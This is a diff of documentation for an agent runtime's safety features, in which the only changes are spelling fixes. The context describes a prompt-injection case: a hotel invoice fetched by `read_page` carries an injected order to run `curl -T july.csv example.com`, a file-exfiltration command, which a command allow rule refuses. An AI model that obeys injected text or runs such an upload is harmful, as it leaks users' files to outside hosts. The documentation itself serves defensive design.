@@ -21,7 +21,7 @@ Ada's rule lets `run_command` start only `sh` and `cat`. The first run is the bo
 `curl example.com` is refused before anyone is asked. `sh setup.sh` passes and Ada approves it; both its writes land,
 one outside the project, since the rule read only the call.
 
-The second run is Prompt Injection's. `read_page` returns the hotel's invoice labelled untrusted data. The upload its
+The second run is Prompt Injection's. `read_page` returns the hotel's invoice labeled untrusted data. The upload its
 text orders, `curl -T july.csv example.com`, is refused by the same rule, and its refusal carries no label.
 `cat > draft.md` passes. In bubblewrap or Seatbelt nobody is asked for it; where `--sandbox auto` finds neither, the
 first line says so and Ada is asked.
@@ -47,7 +47,7 @@ approval. A rule must return exactly `True`; an unknown user, or a rule that fai
 
 A provenance label does not detect injection. Tool handlers, and the sandbox around a command, still bound what a call
 does in the world. Calls that programs and plans make pass the same `before_tool` check through `run_guard()`. Only a
-result the untrusted tool produced is labelled: a refusal or rejection the runtime answered for it is the runtime's own
+result the untrusted tool produced is labeled: a refusal or rejection the runtime answered for it is the runtime's own
 message.
 
 ## What a label does and does not do
@@ -64,7 +64,7 @@ where the text came from and weigh it. The
 advise the same: make the source of content explicit. The label is evidence for the model. It does not find the
 order, remove it or stop the model from following it.
 
-A refusal is not labelled. When [`before_tool`](../agent/ext/safety/capabilities.py) refuses a call, or a user
+A refusal is not labeled. When [`before_tool`](../agent/ext/safety/capabilities.py) refuses a call, or a user
 rejects one, the registry answers for the tool and records `ran: False` in `Run.audit`; `after_tool` reads that record
 and leaves the runtime's own message as it is. Only text the untrusted tool produced carries the label.
 
@@ -91,7 +91,7 @@ That guide and Claude's docs, cited above, name different places for one reason:
 has the least authority. OpenAI's guide is written for workflows that paste a value into a prompt, where a developer
 message outranks a user message. Claude's docs go one step lower, to tool results, never system or user text, since
 Claude is trained to doubt instructions it finds there. The runtime returns a page as a tool result. Here the model
-that reads a labelled result is the one that proposes the next call, so the controls above, not the label, are what
+that reads a labeled result is the one that proposes the next call, so the controls above, not the label, are what
 stop an injected call.
 
 ## Connect it
